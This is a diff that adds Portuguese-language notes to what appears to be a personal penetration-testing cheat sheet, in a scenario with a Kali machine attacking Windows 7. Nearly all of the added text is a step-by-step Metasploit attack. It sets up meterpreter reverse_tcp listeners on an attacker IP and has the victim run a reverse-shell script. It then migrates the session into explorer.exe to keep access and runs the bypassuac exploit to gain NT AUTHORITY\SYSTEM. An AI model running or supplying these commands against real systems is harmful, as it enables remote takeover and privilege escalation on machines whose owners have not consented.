@@ -70,6 +70,47 @@ run #comando para rodar o meterpreter, se aparecer TCP handler on significa que 
 dir   # ver arquivos 
 cd .. # voltar para pastas anteriores da atual
 
-
-
-
+# Escalonamento de previlégio no Windows
+# Nesse cenário será usado o meterpreter no kali, tendo como alvo o Windows7
+msfconsole
+use multi/handler
+set payload windows/meterpreter/reverse_tcp 
+set LHOST 192.168.0.107
+set Lport 4444
+run
+# Será necessário criar um shell reverso para controlar o win7, o cliente terá que rodar esse 
+# scrpit no pc win7 para que de fato possamos controlar o pc win, assim que for executado esse
+# script será estabelecido a conexão (session 1 opened)
+# agora estaremos obtendo informações do win7
+sysinfo  #informação do sistema
+getuid   #informação do usuário
+getsystem # obter a função de administrador do sistema
+getpid  #saber o número do processo da sessão
+ps # informa todos os pids do processo rodando na máquina, pará não perder a comunicação quando 
+o cliente fechar o executavel mude para um dos pids que quase sempre estão ativos na máquina 
+exemplo o pid do explore.exe. Copie o número do pid do explore e use para migrar para esse processo
+migrate xxxx  #migrar a sessão para o processo que você especificar
+shell # acessar o shell do windows que foi invadido
+whoami  #saber o usuário atual logado
+whoami /priv  # saber os privilégios que o usuário atual tem
+exit    #para sair do shell, agora iremos mudar os privilégios explorando o uac que
+#é o controle de usuário do windows.
+background   #executar a sessão em segundo plano
+search uac   #informações dos exploits para o uac, para esse cenário copie o 
+# exploit/windows/local/bypassuac
+use exploit/windows/local/bypassuac   #comando para usar o exploit especificado
+show options  #mostrar opções
+#será necessário definir a sessão, nesse caso use a sessão que foi colocada em background será pelo
+# bypassuac para fazer o escalonamento de privilégio.
+set payload windows/meterpreter/reverse_tcp 
+show targets   #mostra o id para as arquiteturas x86 e x64
+set target 0   #define o ataque para a arquitetura de 32 bist (x86)
+set LHOST 192.168.0.107
+set Lport 2022  #necessário porta diferente da que já sendo usada no caso 4444 já esta ocupada
+show options  # para validar se as informações estão corretas (ip,porta e arquitetura)
+set session 1   # estabelece a comunicação com a sessão que tem o backdoor
+exploit  # comando para rodar o exploit que vai realizar o ataque, se aparecer Started re........on 192...
+# significa que deu certo para ter informações dessa sessão jogque ele em background e digite sessions
+sessions 3 #interage com a sessão 3 use comandos como getuid, getsystem para obter informações
+getuid # se aparecer NT AUTHORITY\SYSTEM significa que foi alterado o privilégio para admin
+whoami /priv  # saber os privilégios que o usuário atual tem 
